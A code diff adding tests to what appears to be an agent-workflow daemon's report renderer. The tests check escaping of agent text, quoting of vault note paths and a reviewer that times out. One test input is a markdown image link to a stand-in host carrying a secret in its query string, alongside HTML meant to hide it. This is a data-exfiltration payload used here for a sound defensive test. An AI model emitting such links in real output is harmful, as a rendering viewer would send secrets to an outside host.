@@ -535,3 +535,45 @@ test('a skipped check, a script, a cut reason and a gate\'s trees are shown; a k
   expect(broken).toContain('reason: as discussed\n');
   expect(broken).toContain('raise api:"a.txt":1 "a better name": listed at the pr gate\n'); // the other runs are whole
 });
+
+// ---- The final fix wave of plan 5
+
+test('quoted agent text holds no HTML and no link a viewer would render or fetch', async () => { // D-M2
+  const env = await atPrGate();
+  const { repo } = env;
+  const bad = 'may I <details><summary>ok</summary> ![x](http://h.example/?d=SECRET) <!-- hide';
+  const ask = repo.insertAsk({ ticket: 'S-1', runId: runOf(env, 'build').id, type: 'approve', title: bad, body: 'b', options: [], kind: 'agent', subject: null });
+  repo.answerAsk(ask.id, 'approve', null, '--> <b>why</b> [a](http://x)');
+  repo.updateTicket('S-1', { title: '<img src=x> [t](u)' });
+  const text = textOf(env);
+  expect(text).toContain(`#${ask.id} agent "may I ‹details›‹summary›ok‹/summary› ![x] (http://h.example/?d=SECRET) ‹!-- hide": approved by the human at `);
+  expect(text).toContain('reason: --› ‹b›why‹/b› [a] (http://x)\n');
+  expect(text).toContain('Title: "‹img src=x› [t] (u)"\n');
+  expect(text).not.toMatch(/[<>]|\]\(/); // nowhere in the file: the daemon's own words hold none either
+});
+
+test('a note\'s path in the Vault part stands between quotes, as every word an agent chose does', async () => { // D-M3
+  const env = await atPrGate();
+  env.repo.log({ ticket: 'S-1', actor: 'daemon', action: 'vault.write', reason: `notes/a "b" <i>.md ${'a'.repeat(40)}` });
+  env.repo.log({ ticket: 'S-1', actor: 'daemon', action: 'vault.revert', reason: `${'a'.repeat(40)} reverted by ${'b'.repeat(40)}` });
+  expect(textOf(env)).toContain(`## Vault\nwrite: "notes/a 'b' ‹i›.md" ${'a'.repeat(40)}\nrevert: ${'a'.repeat(40)} reverted by ${'b'.repeat(40)}\n`);
+});
+
+test('a reviewer the panel passed without has its line under its run', async () => { // D-M4
+  const env = await flowEnv(undefined, [{ id: 'build', owner: 'minimalist', prompt: 'prompts/build.md', self_audit: false }, STAGES[3]!, STAGES[4]!]);
+  await env.engine.addTicket({ project: 'shop', key: 'S-1', title: 'T', body: 'B' });
+  await env.engine.startTicket('S-1');
+  await env.engine.agentDone({ runId: runOf(env, 'build').id }, pass);
+  await env.engine.idle();
+  await review(env, 'planner2');
+  for (let i = 0; i < 2; i++) { // skeptic never reports: two tries, each to its timeout
+    env.clock.t += 3_600_000;
+    await env.engine.tick();
+    await env.engine.idle();
+  }
+  expect(openAsk(env.repo, 'S-1')).toMatchObject({ kind: 'reviewer', title: 'review: reviewer skeptic did not finish' });
+  await answer(env.engine, env.repo, 'S-1', 'approve');
+  await env.engine.idle();
+  const text = textOf(env);
+  expect(text).toMatch(/### 02-review: passed, proof judged, drover, round 1, [^\n]*\npanel planner2: 0 blocking, 0 to raise, 0 nits\npanel skeptic: did not finish; passed without it\n/);
+});
